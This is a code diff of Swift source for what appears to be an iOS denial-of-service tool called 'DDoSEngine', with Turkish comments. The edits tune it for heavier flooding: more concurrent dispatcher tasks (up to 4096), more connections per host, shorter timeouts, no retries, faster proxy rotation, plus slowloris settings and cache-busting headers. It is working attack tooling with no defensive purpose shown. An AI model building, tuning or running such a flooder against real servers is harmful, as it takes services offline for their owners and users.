@@ -190,7 +190,7 @@ final class ProxyPool {
         h.attempts += 1; h.consecutiveFails += 1
         h.inFlight = Swift.max(0, h.inFlight - 1)
         h.okEWMA = h.okEWMA * 0.75
-        if hard || h.consecutiveFails >= 3 {
+        if hard || h.consecutiveFails >= 1 { // HATA: 3 yerine 1 yapıldı (Anında soğumaya al)
             let cd = Swift.min(60.0, Double(5 * h.consecutiveFails))
             h.cooldownUntil = Date().addingTimeInterval(cd)
         }
@@ -1078,7 +1078,7 @@ final class DDoSEngine: ObservableObject {
         var rotateMethods: [String] = []
         var randomizeHeaderValues: Bool = true
         var skipBody: Bool = true
-        var retryMax: Int = 2
+        var retryMax: Int = 0 // VARSAYILAN 0 YAPILDI (Hız için)
         var pathWordlist: [String] = []
         var slowlorisCount: Int = 200
         var slowlorisKeepAlive: TimeInterval = 10
@@ -1099,7 +1099,7 @@ final class DDoSEngine: ObservableObject {
         primaryTarget = o.targets.first?.absoluteString ?? "?"
         startedAt = Date()
         logs = []; logRing.clear(); latency.clear(); timeSeries.clear()
-        series = []; errors = [:] // HATA DÜZELTİLDİ
+        series = []; errors = [:]
         stats = DDoSStats(startedAt: Date())
         warmupPhase = o.warmupSeconds > 0
         idlePrev = UIApplication.shared.isIdleTimerDisabled
@@ -1123,7 +1123,7 @@ final class DDoSEngine: ObservableObject {
             guard let self else { return }
             let deadline = Date().addingTimeInterval(Swift.min(Swift.max(o.duration, 1.0), 3600.0))
             while Date() < deadline {
-                try? await Task.sleep(nanoseconds: 500_000_000)
+                try? await Task.sleep(nanoseconds: 200_000_000) // LOGLAR DAHA HIZLI AKSIN (0.2s)
                 if Task.isCancelled { break }
                 await MainActor.run { self.tick() }
                 let alive = await self.running
@@ -1145,13 +1145,13 @@ final class DDoSEngine: ObservableObject {
         for t in o.targets { preResolve(t.host ?? "") }
 
         let cfg = URLSessionConfiguration.ephemeral
-        cfg.timeoutIntervalForRequest = 12
-        cfg.timeoutIntervalForResource = 20
+        cfg.timeoutIntervalForRequest = 3 // 12'den 3'E DÜŞÜRÜLDÜ (Hız ve Log akışı için)
+        cfg.timeoutIntervalForResource = 5
         cfg.requestCachePolicy = .reloadIgnoringLocalCacheData
         cfg.httpShouldSetCookies = false
         cfg.httpCookieAcceptPolicy = .never
         cfg.waitsForConnectivity = false
-        cfg.httpMaximumConnectionsPerHost = 8
+        cfg.httpMaximumConnectionsPerHost = 64 // ARTIRILDI
         cfg.httpAdditionalHeaders = o.headers
         cfg.tlsMinimumSupportedProtocolVersion = .TLSv12
         cfg.multipathServiceType = .none
@@ -1180,7 +1180,7 @@ final class DDoSEngine: ObservableObject {
         let bodyData = allowBody ? o.body : nil
         let headers = o.headers
 
-        let dispatcherCount = Swift.max(64, Swift.min(initial * 2, 1024))
+        let dispatcherCount = Swift.max(256, Swift.min(initial * 4, 4096)) // DISPATCHER ARTIRILDI
         for _ in 0..<dispatcherCount {
             let t = Task.detached(priority: .high) { [ctx] in
                 await DDoSEngine.dispatcherLoop(ctx: ctx, method: method, headers: headers, body: bodyData)
@@ -1420,7 +1420,7 @@ final class DDoSEngine: ObservableObject {
             req.httpMethod = chosenMethod
             req.httpBody = body
             req.assumesHTTP3Capable = true
-            req.timeoutInterval = 12
+            req.timeoutInterval = 3 // 12 yerine 3s (hız)
             for (k, v) in h { req.setValue(v, forHTTPHeaderField: k) }
             req.setValue("no-store, no-cache", forHTTPHeaderField: "Cache-Control")
 
